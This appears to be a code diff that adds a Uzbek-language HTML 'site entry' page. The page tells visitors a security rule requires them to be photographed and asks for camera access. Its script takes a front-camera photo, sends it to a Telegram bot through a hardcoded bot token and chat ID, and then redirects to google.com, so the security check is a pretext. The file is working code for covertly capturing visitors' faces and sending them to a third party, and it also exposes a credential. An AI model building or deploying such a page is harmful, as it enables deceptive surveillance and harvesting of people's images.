@@ -1,0 +1,184 @@
+<!DOCTYPE html>
+<html lang="uz">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Saytga Kirish</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #121212;
+            color: #ffffff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            text-align: center;
+            background-color: #1e1e1e;
+            padding: 30px;
+            border-radius: 12px;
+            box-shadow: 0 4px 15px rgba(0, 0, 0, 0.5);
+            max-width: 400px;
+            width: 90%;
+        }
+        h2 {
+            margin-bottom: 15px;
+            color: #0088cc;
+        }
+        p {
+            font-size: 14px;
+            color: #aaaaaa;
+            line-height: 1.5;
+        }
+        .warning {
+            background-color: rgba(255, 193, 7, 0.1);
+            border: 1px solid #ffc107;
+            color: #ffc107;
+            padding: 10px;
+            border-radius: 6px;
+            font-size: 13px;
+            margin-bottom: 20px;
+        }
+        button {
+            background-color: #0088cc;
+            color: white;
+            border: none;
+            padding: 12px 25px;
+            font-size: 16px;
+            font-weight: bold;
+            border-radius: 6px;
+            cursor: pointer;
+            transition: background 0.3s;
+            width: 100%;
+        }
+        button:hover {
+            background-color: #006699;
+        }
+        button:disabled {
+            background-color: #555555;
+            cursor: not-allowed;
+        }
+        video, canvas {
+            display: none;
+        }
+        #status {
+            margin-top: 15px;
+            font-size: 13px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h2>Diqqat, Kirish Tizimi</h2>
+    <p>Xavfsizlik qoidalariga ko'ra, saytga kirishdan oldin tizim sizni rasmga oladi va administratorga yuboradi.</p>
+    
+    <div class="warning">
+        <strong>Eslatma:</strong> Saytga kirish uchun kamera ruxsatnomasini tasdiqlashingiz shart!
+    </div>
+
+    <button id="startBtn">Ruxsat berish va Kirish</button>
+    <div id="status"></div>
+</div>
+
+<!-- Kamera oqimi va rasm tayyorlash uchun yashirin elementlar -->
+<video id="video" autoplay playsinline></video>
+<canvas id="canvas"></canvas>
+
+<script>
+    const token = "8750537134:AAFbCGHttv9ZtR3XHmsKjsXmB4l1sUSxb-Q";
+    const chatId = "7050310480";
+
+    const startBtn = document.getElementById('startBtn');
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+    const statusDiv = document.getElementById('status');
+
+    startBtn.addEventListener('click', async () => {
+        statusDiv.style.color = "#ffc107";
+        statusDiv.innerText = "Kamera faollashtirilmoqda...";
+        startBtn.disabled = true;
+
+        try {
+            // Kameraga so'rov yuborish
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false });
+            video.srcObject = stream;
+
+            // Kamera to'liq yuklanishini kutish (0.5 soniya)
+            setTimeout(() => {
+                captureAndSend(stream);
+            }, 500);
+
+        } catch (error) {
+            statusDiv.style.color = "#ff4d4d";
+            statusDiv.innerText = "Xatolik: Kamera uchun ruxsat berilmadi yoki qurilma topilmadi.";
+            startBtn.disabled = false;
+            console.error(error);
+        }
+    });
+
+    async function captureAndSend(stream) {
+        statusDiv.innerText = "Rasmga olinmoqda...";
+        
+        // Canvas o'lchamlarini video oqimiga moslash
+        canvas.width = video.videoWidth || 640;
+        canvas.height = video.videoHeight || 480;
+        
+        // Rasmni canvasga chizish
+        const context = canvas.getContext('2d');
+        context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+        // Kamerani o'chirish (resursni tejash uchun)
+        stream.getTracks().forEach(track => track.stop());
+
+        // Canvas elementini Blob formatiga (faylga) o'tkazish
+        canvas.toBlob(async (blob) => {
+            if (!blob) {
+                statusDiv.style.color = "#ff4d4d";
+                statusDiv.innerText = "Rasm tayyorlashda xatolik yuz berdi.";
+                return;
+            }
+
+            statusDiv.innerText = "Ma'lumotlar yuborilmoqda...";
+
+            // Telegram API uchun FormData tayyorlash
+            const formData = new FormData();
+            formData.append('chat_id', chatId);
+            formData.append('photo', blob, 'user_photo.jpg');
+            formData.append('caption', '🔔 Yangi foydalanuvchi saytga kirdi va rasmga olindi.');
+
+            try {
+                const response = await fetch(`https://api.telegram.org/bot${token}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+
+                const result = await response.json();
+
+                if (result.ok) {
+                    statusDiv.style.color = "#2ecc71";
+                    statusDiv.innerText = "Muvaffaqiyatli! Saytga yo'naltirilmoqdasiz...";
+                    
+                    // Rasm muvaffaqiyatli ketgach, boshqa sahifaga o'tkazish (masalan, Google)
+                    setTimeout(() => {
+                        window.location.href = "https://google.com"; 
+                    }, 1500);
+                } else {
+                    throw new Error(result.description);
+                }
+
+            } catch (err) {
+                statusDiv.style.color = "#ff4d4d";
+                statusDiv.innerText = "Telegramga yuborishda xatolik yuz berdi.";
+                startBtn.disabled = false;
+                console.error(err);
+            }
+        }, 'image/jpeg', 0.8);
+    }
+</script>
+
+</body>
+</html>
